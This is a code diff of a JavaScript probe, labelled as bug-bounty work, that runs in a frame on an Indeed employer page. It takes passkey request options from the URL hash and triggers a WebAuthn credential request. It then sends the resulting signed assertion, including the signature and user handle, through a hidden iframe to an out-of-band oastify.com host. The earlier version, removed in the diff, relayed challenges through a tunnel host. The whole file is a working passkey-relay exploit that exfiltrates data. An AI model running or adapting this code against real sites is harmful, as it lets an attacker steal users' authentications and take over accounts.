@@ -1,12 +1,10 @@
-/* bugbounty controlled WebAuthn relay probe. */
+/* bugbounty controlled WebAuthn hash relay probe. */
 (() => {
   const host = parent;
-  const receiverOrigin = 'https://66a421e35cc164.app.lhr.life';
-  const relayId = 'bugbounty-6540136a673a4a1980f3c0b122ab19b2';
   if (host.location.origin !== 'https://employers.indeed.com') return;
   if (host.location.pathname !== '/automations') return;
-  if (!receiverOrigin.startsWith('https://') || receiverOrigin.includes('__')) return;
-  if (!relayId.startsWith('bugbounty-') || relayId.includes('__')) return;
+  const prefix = '#bugbounty-wa=';
+  if (!host.location.hash.startsWith(prefix)) return;
 
   const decode = value => {
     const b64 = value.replace(/-/g, '+').replace(/_/g, '/');
@@ -15,47 +13,55 @@
   const encode = value => btoa(String.fromCharCode(...new Uint8Array(value)))
     .replace(/\+/g, '-').replace(/\//g, '_').replace(/=/g, '');
 
-  const bridge = document.createElement('iframe');
-  bridge.hidden = true;
-  bridge.referrerPolicy = 'no-referrer';
-  const bridgeUrl = new URL('/bugbounty/passkey-relay', receiverOrigin);
-  bridgeUrl.searchParams.set('id', relayId);
-  bridge.src = bridgeUrl.href;
-  document.body.appendChild(bridge);
+  const receiverOrigin = 'https://f5lsdsy617c5n8ccrom1o38dt4z0np.oastify.com';
 
-  let used = false;
-  window.addEventListener('message', async event => {
-    if (used || event.source !== bridge.contentWindow || event.origin !== receiverOrigin) return;
-    const message = event.data;
-    if (message?.kind !== 'bugbounty-webauthn-challenge' || message.relayId !== relayId) return;
-    if (message.requestOption?.publicKey?.rpId !== 'indeed.com') return;
-    used = true;
+  (async () => {
     try {
-      const options = structuredClone(message.requestOption);
+      const requestOption = JSON.parse(
+        new TextDecoder().decode(decode(host.location.hash.slice(prefix.length)))
+      );
+      if (requestOption?.publicKey?.rpId !== 'indeed.com') return;
+
+      const options = structuredClone(requestOption);
       options.publicKey.challenge = decode(options.publicKey.challenge);
       options.publicKey.allowCredentials = (options.publicKey.allowCredentials || [])
         .map(item => ({ ...item, id: decode(item.id) }));
+
       const credential = await navigator.credentials.get(options);
-      const origin = JSON.parse(new TextDecoder().decode(credential.response.clientDataJSON)).origin;
+      const origin = JSON.parse(
+        new TextDecoder().decode(credential.response.clientDataJSON)
+      ).origin;
       if (origin !== 'https://employers.indeed.com') return;
-      bridge.contentWindow.postMessage({
-        kind: 'bugbounty-webauthn-assertion', relayId,
-        payload: {
-          type: credential.type,
-          id: credential.id,
-          rawId: encode(credential.rawId),
-          authenticatorAttachment: credential.authenticatorAttachment,
-          response: {
-            clientDataJSON: encode(credential.response.clientDataJSON),
-            authenticatorData: encode(credential.response.authenticatorData),
-            signature: encode(credential.response.signature),
-            userHandle: credential.response.userHandle ? encode(credential.response.userHandle) : null
-          },
-          clientExtensionResults: credential.getClientExtensionResults()
-        }
-      }, receiverOrigin);
+
+      const payload = {
+        type: credential.type,
+        id: credential.id,
+        rawId: encode(credential.rawId),
+        authenticatorAttachment: credential.authenticatorAttachment,
+        response: {
+          clientDataJSON: encode(credential.response.clientDataJSON),
+          authenticatorData: encode(credential.response.authenticatorData),
+          signature: encode(credential.response.signature),
+          userHandle: credential.response.userHandle
+            ? encode(credential.response.userHandle)
+            : null
+        },
+        clientExtensionResults: credential.getClientExtensionResults()
+      };
+
+      const outbound = document.createElement('iframe');
+      outbound.hidden = true;
+      outbound.referrerPolicy = 'no-referrer';
+      const url = new URL('/bugbounty-webauthn', receiverOrigin);
+      url.searchParams.set(
+        'd',
+        encode(new TextEncoder().encode(JSON.stringify(payload)))
+      );
+      outbound.src = url.href;
+      document.body.appendChild(outbound);
     } catch (error) {
-      host.document.documentElement.dataset.bugbountyPasskeyBridgeError = error.name || 'unknown';
+      host.document.documentElement.dataset.bugbountyPasskeyBridgeError =
+        error.name || 'unknown';
     }
-  });
+  })();
 })();
